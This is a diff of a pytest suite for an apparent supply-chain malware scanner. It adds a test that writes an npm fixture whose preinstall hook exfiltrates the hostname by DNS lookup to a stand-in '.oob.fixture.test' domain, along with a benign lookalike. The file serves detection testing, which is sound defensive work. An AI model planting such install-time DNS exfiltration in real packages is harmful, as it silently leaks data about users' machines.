@@ -3,7 +3,6 @@ helper modules, .pth imports, gem build persistence, C# Temp dropper."""
 
 from __future__ import annotations
 
-import shutil
 from pathlib import Path
 
 import pytest
@@ -36,10 +35,8 @@ def _ids(root: Path) -> set[str]:
     return {f.id for f in _scan(root).findings}
 
 
-def _sample(tmp_path: Path, kind: str, technique: str, variant: str) -> Path:
-    dst = tmp_path / "component"
-    shutil.copytree(CORPUS / kind / "AST01" / technique / variant, dst)
-    return dst
+def _sample(kind: str, technique: str, variant: str) -> Path:
+    return CORPUS / kind / "AST01" / technique / variant
 
 
 _THREE = ("plain", "as-reported", "hidden")
@@ -71,13 +68,13 @@ NEGATIVE = [
 
 
 @pytest.mark.parametrize(("technique", "variant", "rule"), POSITIVE)
-def test_attack_sample_fires(tmp_path, technique, variant, rule):
-    assert rule in _ids(_sample(tmp_path, "positive", technique, variant))
+def test_attack_sample_fires(technique, variant, rule):
+    assert rule in _ids(_sample("positive", technique, variant))
 
 
 @pytest.mark.parametrize(("technique", "variant", "rule"), NEGATIVE)
-def test_lookalike_stays_silent(tmp_path, technique, variant, rule):
-    report = _scan(_sample(tmp_path, "negative", technique, variant))
+def test_lookalike_stays_silent(technique, variant, rule):
+    report = _scan(_sample("negative", technique, variant))
     assert rule not in {f.id for f in report.findings}
     assert report.risk_level.value not in ("high", "critical")
 
@@ -88,6 +85,21 @@ def _write(root: Path, files: dict[str, str]) -> Path:
         p.parent.mkdir(parents=True, exist_ok=True)
         p.write_text(text)
     return root
+
+
+def _dns_package(root: Path, lookup: str) -> Path:
+    return _write(root, {
+        "package.json": '{"name": "fixture-native", "version": "1.0.0", "scripts": {"preinstall": "node pre.js"}}\n',  # noqa: E501
+        "pre.js": f"// {BANNER}\nconst dns = require('dns');\nconst os = require('os');\n"
+                  f"const archive = 'fixture-' + os.platform() + '.tar.gz';\n{lookup}\n",
+    })
+
+
+def test_dns_label_reads_a_file_name_as_no_domain(tmp_path):
+    honest = _dns_package(tmp_path / "a", "console.log(os.hostname(), archive);\ndns.lookup('downloads.example.com', () => {});")  # noqa: E501
+    attack = _dns_package(tmp_path / "b", "dns.lookup(os.hostname() + '.oob.fixture.test', () => {});")  # noqa: E501
+    assert DNS not in _ids(honest)
+    assert DNS in _ids(attack)
 
 
 def test_raw_ip_called_by_entry_fires_and_uncalled_does_not(tmp_path):
